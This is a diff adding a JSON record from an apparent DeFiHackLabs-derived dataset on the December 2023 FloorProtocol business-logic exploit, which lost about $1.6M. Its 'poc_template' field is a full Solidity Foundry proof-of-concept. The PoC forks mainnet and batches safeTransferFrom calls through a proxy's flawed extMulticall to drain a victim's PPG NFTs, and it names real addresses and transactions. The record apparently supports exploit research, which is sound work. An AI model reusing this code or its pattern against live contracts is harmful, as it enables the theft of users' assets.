@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20231217_floorprotocol",
+  "slug": "floorprotocol_businesslogicfl",
+  "vuln_type": "Business Logic Flaw",
+  "protocol_name": "FloorProtocol",
+  "attack_date": "2023-12-17",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "FloorProtocol - Business Logic Flaw - Lost: ~$1,6M - Lost: ~$1,6M",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~1,6M\n// Attacker : https://etherscan.io/address/0x4d0d746e0f66bf825418e6b3def1a46ec3c0b847\n// Attack Contract : https://etherscan.io/address/0x7e5433f02f4bf07c4f2a2d341c450e07d7531428\n// Vulnerable Contract : https://etherscan.io/address/0xc538d17a6aacc5271be5f51b891e2e92c8187edd\n// Attack Tx : https://explorer.phalcon.xyz/tx/eth/0xec8f6d8e114caf8425736e0a3d5be2f93bbea6c01a50a7eeb3d61d2634927b40\n// Other attack txs: https://explorer.phalcon.xyz/tx/eth/0xfb9942a119c45adab3980639cd829e57b41449e3b82d610892da4bb921e81d9c\n// https://explorer.phalcon.xyz/tx/eth/0xa329b27fbe0f7b7f92060a9e5370fdf03d60e5c4835f09d7234e5bbecf417ccf\n\n// @Analysis\n// https://protos.com/floor-protocol-exploited-bored-apes-and-pudgy-penguins-gone/\n// https://twitter.com/0xfoobar/status/1736190355257627064\n// https://defimon.xyz/exploit/mainnet/0x7e5433f02f4bf07c4f2a2d341c450e07d7531428\n\ninterface IPPGToken is IERC721 {\n    function tokenOfOwnerByIndex(address owner, uint256 index) external view returns (uint256);\n}\n\ninterface IERC1967Proxy {\n    struct CallData {\n        address target;\n        bytes callData;\n    }\n\n    function extMulticall(\n        CallData[] memory calls\n    ) external returns (bytes[] memory);\n}\n\ncontract ContractTest is Test {\n    IPPGToken private constant PPG = IPPGToken(0xBd3531dA5CF5857e7CfAA92426877b022e612cf8);\n    IERC1967Proxy private constant ERC1967Proxy = IERC1967Proxy(0x49AD262C49C7aA708Cc2DF262eD53B64A17Dd5EE);\n    address private constant victim = 0xe5442aE87E0fEf3F7cc43E507adF786c311a0529;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 18_802_287);\n        vm.label(address(PPG), \"PPG\");\n        vm.label(address(ERC1967Proxy), \"ERC1967Proxy\");\n        vm.label(victim, \"victim\");\n    }\n\n    function testExploit() public {\n        emit log_named_uint(\"Victim PPG token balance before attack\", PPG.balanceOf(victim));\n        emit log_named_uint(\"Attacker PPG token balance before attack\", PPG.balanceOf(address(this)));\n\n        IERC1967Proxy.CallData[] memory calls = new IERC1967Proxy.CallData[](PPG.balanceOf(victim));\n\n        for (uint256 i; i < PPG.balanceOf(victim); ++i) {\n            uint256 id = PPG.tokenOfOwnerByIndex(victim, i);\n            bytes memory data =\n                abi.encodeWithSignature(\"safeTransferFrom(address,address,uint256)\", victim, address(this), id);\n            IERC1967Proxy.CallData memory callData = IERC1967Proxy.CallData({target: address(PPG), callData: data});\n            calls[i] = callData;\n        }\n        // Flawed function\n        ERC1967Proxy.extMulticall(calls);\n\n        emit log_named_uint(\"Victim PPG token balance after attack\", PPG.balanceOf(victim));\n        emit log_named_uint(\"Attacker PPG token balance after attack\", PPG.balanceOf(address(this)));\n    }\n\n    function onERC721Received(\n        address operator,\n        address from,\n        uint256 tokenId,\n        bytes calldata data\n    ) external pure returns (bytes4) {\n        return this.onERC721Received.selector;\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-12/FloorProtocol_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$1,6M"
+  }
+}
